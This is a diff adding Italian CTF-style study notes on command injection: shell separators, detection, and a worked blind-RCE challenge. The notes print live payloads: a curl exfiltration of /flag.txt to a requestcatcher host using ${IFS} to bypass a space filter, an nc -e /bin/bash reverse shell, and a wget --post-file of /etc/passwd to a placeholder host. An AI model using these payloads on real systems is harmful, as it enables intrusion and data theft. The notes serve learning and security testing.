@@ -1,0 +1,81 @@
+================================================================================
+COMMAND INJECTION
+================================================================================
+
+1. DEFINIZIONE
+--------------------------------------------------------------------------------
+  Input non sanitizzato passato a una system shell (bash).
+
+  Esempio PHP vulnerabile:
+    system("ping " . $_GET['host']);
+
+  Input: example.com; ls → esegue ping E ls.
+
+
+2. SEPARATORI COMUNI
+--------------------------------------------------------------------------------
+  ;           command separator
+  \n          newline
+  && / ||     logical operators
+  $(cmd)      command substitution
+  `cmd`       backtick substitution
+
+
+3. RILEVAMENTO
+--------------------------------------------------------------------------------
+  BlackBox:
+    - Analizza se l'app usa tool esterni
+    - Testa caratteri speciali per errori
+    - Comando inesistente → errore bash
+    - sleep 5 → timing attack
+    - Pingback: wget http://tuo-ngrok/ping
+
+  WhiteBox:
+    - Cerca sink: exec(), system(), popen(), eval(), backticks
+
+
+4. TECNICHE AVANZATE
+--------------------------------------------------------------------------------
+  /dev/tcp/host/port:  echo data > /dev/tcp/localhost/1337
+  DNS pingback:        dig tuo.dnsbin.net
+
+
+5. BLIND RCE (SENZA OUTPUT VISIBILE)
+--------------------------------------------------------------------------------
+  Challenge WEB 1 - Obiettivo: leggere /flag.txt
+
+  Restrizioni:
+    - Blind RCE (no output sulla pagina)
+    - No spaces (spazio bloccato)
+
+  Strategia: Esfiltrazione Out-of-Band (OOB) con curl.
+
+  Payload finale:
+    google.com;curl${IFS}https://suca.requestcatcher.com/$(cat${IFS}/flag.txt)
+
+  Analisi:
+    google.com;              → chiude primo comando
+    curl                     → chiama server esterno
+    ${IFS}                   → spazio invisibile (Internal Field Separator)
+    $(cat${IFS}/flag.txt)    → legge flag e la mette nell'URL
+
+  Concetti chiave:
+    - Blind RCE → fallo "uscire" via HTTP o DNS
+    - Separatori: ; & && | ||
+    - Bypass: less/more se cat bloccato, /fl* se path filtrato
+
+
+6. RECUPERO OUTPUT (BLIND INJECTION)
+--------------------------------------------------------------------------------
+  Tecnica              | Pro                    | Contro
+  ---------------------|------------------------|---------------------------
+  File redirect        | Semplice               | Serve dir web-accessible
+  Reverse shell        | Interattivo            | Richiede porte aperte
+  HTTP exfil           | File interi            | Dipende da wget/curl
+  DNS                  | Evade firewall         | Solo piccoli dati
+
+  Esempi:
+    ls > /static/output.txt
+    nc -e /bin/bash tuoip 1337
+    wget --post-file=/etc/passwd http://tuoip/
+    wget http://tuoip/$(whoami)
